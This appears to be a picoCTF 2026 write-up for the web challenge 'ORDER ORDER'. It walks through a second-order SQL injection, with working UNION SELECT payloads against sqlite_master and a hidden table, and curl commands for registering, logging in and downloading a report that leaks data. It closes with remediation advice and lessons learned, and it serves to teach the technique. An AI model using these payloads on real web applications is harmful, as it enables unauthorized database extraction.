@@ -1,0 +1,157 @@
+CTF Write-up: ORDER ORDER
+picoCTF 2026
+Web Exploitation
+Hard
+Challenge: ORDER ORDER
+Author: Darkraicg492
+Category: Web Exploitation
+Main vulnerability: Second-Order SQL Injection
+Database: SQLite
+1. Challenge Description
+The challenge asks us to retrieve a flag from a website. The description says:
+Can you try to get the flag from our website. I've prepared my queries everywhere! I think!
+
+The phrase "queries everywhere" is a clue that SQL injection may be involved.
+
+The important discovery in this challenge is that the injection does not necessarily execute when we submit our input. Instead, malicious input is stored first and executed later when another feature uses that stored data.
+
+This is known as Second-Order SQL Injection. picoCTF 2026 Web Exploitation Solution+1
+
+2. Reconnaissance
+I opened the challenge instance and explored the available functionality.
+
+The application provides:
+- User registration
+- User login
+- An expense-tracking dashboard
+- Expense management
+- Report generation
+- Report downloading
+I registered a normal test account and explored the dashboard.
+
+The report-generation functionality became particularly interesting because it retrieves stored user data and generates a downloadable CSV report.
+
+Pentester's observation: Do not focus only on login forms. Every feature that stores, retrieves, processes, or displays user-controlled data can introduce an injection point.
+3. Discovering the SQL Injection
+I first investigated the registration functionality rather than attacking the login page.
+
+The registration endpoint accepts a username and password. By testing SQL syntax in the username field, I could investigate whether the application was vulnerable.
+
+I used the following test payload:
+a' UNION SELECT name, sql, '2026-01-01' FROM sqlite_master --
+Example using curl:
+curl -X POST http://HOST:PORT/register \
+-d "username=a' UNION SELECT name, sql, '2026-01-01' FROM sqlite_master --&password=test123"
+Replace HOST:PORT with the address and port provided by your challenge instance.
+Why use sqlite_master?
+SQLite maintains a special table called sqlite_master containing database schema information.
+
+It can reveal:
+- Table names
+- Table definitions
+- Column information through table definitions
+The response revealed an unusual table name:
+aDNyM19uMF9mMTRn
+I suspected this was important because it did not look like a normal table name.
+
+I decoded it using Base64:
+echo -n 'aDNyM19uMF9mMTRn' | base64 -d
+Output:
+h3r3_n0_f14g
+This unusual identifier was a clue pointing toward the hidden flag table. picoCTF 2026 Web Exploitation Solution+1
+
+4. Understanding the Vulnerability
+At this point, I identified the key vulnerability: Second-Order SQL Injection.
+
+It works in two stages:
+Stage 1 – Store
+Registration
+
+Submit a username containing SQL injection syntax. The application stores the username.
+Stage 2 – Execute
+Report generation
+
+The application retrieves the stored username and uses it in another SQL query. The injection executes at this point.
+Result
+Report download
+
+The injected query adds database records to the generated CSV report.
+This explains why testing only the registration or login response may not reveal the vulnerability. Web Exploitation Write-Up · ethersec+1
+
+5. Exploitation – Extracting the Hidden Table
+After identifying the hidden table, I prepared another SQL injection payload to retrieve its contents.
+
+The payload was:
+b' UNION SELECT name, value, '2026-01-01' FROM aDNyM19uMF9mMTRn --
+I used three columns because the report query expects three columns.
+
+The query selects:
+- name – the record name.
+- value – the corresponding stored value.
+- '2026-01-01' – a constant used to fill the third column.
+I registered a new account using this payload as the username:
+curl -X POST http://HOST:PORT/register \
+-d "username=b' UNION SELECT name, value, '2026-01-01' FROM aDNyM19uMF9mMTRn --&password=test123"
+Important: Keep the injected username intact. Do not overwrite it with a normal username before generating the report.
+6. Login with the Injected Account
+After registration, I logged in using the same username and password.
+curl -c cookie.jar -X POST http://HOST:PORT/login \
+-d "username=b' UNION SELECT name, value, '2026-01-01' FROM aDNyM19uMF9mMTRn --&password=test123"
+The -c cookie.jar option saves the session cookie.
+
+This is important because the report-generation functionality requires an authenticated session.
+7. Generate and Download the Report
+With the authenticated session, I generated the report:
+curl -b cookie.jar \
+http://HOST:PORT/report/generate
+Then I downloaded the generated report:
+curl -b cookie.jar \
+http://HOST:PORT/report/download -o report.csv
+Finally, I inspected the CSV:
+cat report.csv
+The report should contain additional database records, including the flag record.
+
+The flag follows this format:
+picoCTF{...}
+Copy the actual flag from your challenge instance.
+picoCTF 2026 Web Exploitation Solution+1
+8. Why Did This Attack Work?
+The application uses stored user-controlled data in a later SQL query without safely parameterizing that query.
+
+The vulnerability is therefore not limited to the original registration request.
+
+The important lesson is:
+
+Data does not become trustworthy simply because it has already been saved in a database.
+
+A value entered during registration can become dangerous when another application feature uses it in an SQL query.
+9. Recommended Remediation
+Developers should use parameterized queries at every point where user-controlled data interacts with SQL.
+
+For example:
+cursor.execute(    "SELECT * FROM expenses WHERE username = ?",    (username,))
+They should also:
+- Validate user input.
+- Avoid constructing SQL statements through string concatenation.
+- Protect report-generation queries.
+- Restrict access to sensitive database tables.
+- Avoid exposing internal database information.
+10. Lessons Learned as a Pentester
+Through this challenge, I learned:
+1. How to investigate registration and login functionality.
+2. How to enumerate SQLite database tables using sqlite_master.
+3. How to recognize and decode Base64-encoded identifiers.
+4. How UNION SELECT can retrieve additional database records.
+5. How Second-Order SQL Injection works.
+6. Why report-generation features deserve security testing.
+7. Why stored user input must always be treated as untrusted.
+Conclusion
+ORDER ORDER demonstrates a Second-Order SQL Injection vulnerability in which malicious input is stored during registration and executed later when the application generates a report.
+
+The challenge highlights the importance of testing the entire application workflow rather than concentrating only on login forms.
+
+References:
+- ORDER ORDER – picoCTF Solutions walkthrough
+- picoCTF 2026 Web Exploitation write-up
+- ORDER ORDER – technical walkthrough
+Pentester's key takeaway: When testing a web application, investigate all input points and workflows: registration, login, profile updates, expense management, and report generation. A vulnerability may be introduced in one feature and triggered by another.
